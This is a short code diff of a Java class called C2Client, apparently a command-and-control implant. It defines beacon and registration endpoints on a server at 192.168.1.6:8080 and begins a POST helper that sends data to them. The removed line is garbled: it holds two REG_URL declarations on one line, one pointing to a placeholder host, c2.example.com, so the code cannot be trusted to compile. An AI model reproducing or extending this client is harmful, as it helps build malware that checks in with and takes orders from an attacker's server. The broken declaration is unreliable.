@@ -9,8 +9,10 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 
 public class C2Client {
+    private static final String TAG = "C2";
     private static final String C2_URL = "http://192.168.1.6:8080/api/v1/beacon";
-    private static final String REG_URL = "http://192.168.1.6:8080/api/v1/register";    private static final String REG_URL = "https://c2.example.com/api/v1/register";
+    private static final String REG_URL = "http://192.168.1.6:8080/api/v1/register";
+
     private static String post(String url, String body) throws Exception {
         HttpURLConnection c = (HttpURLConnection) new URL(url).openConnection();
         c.setRequestMethod("POST");
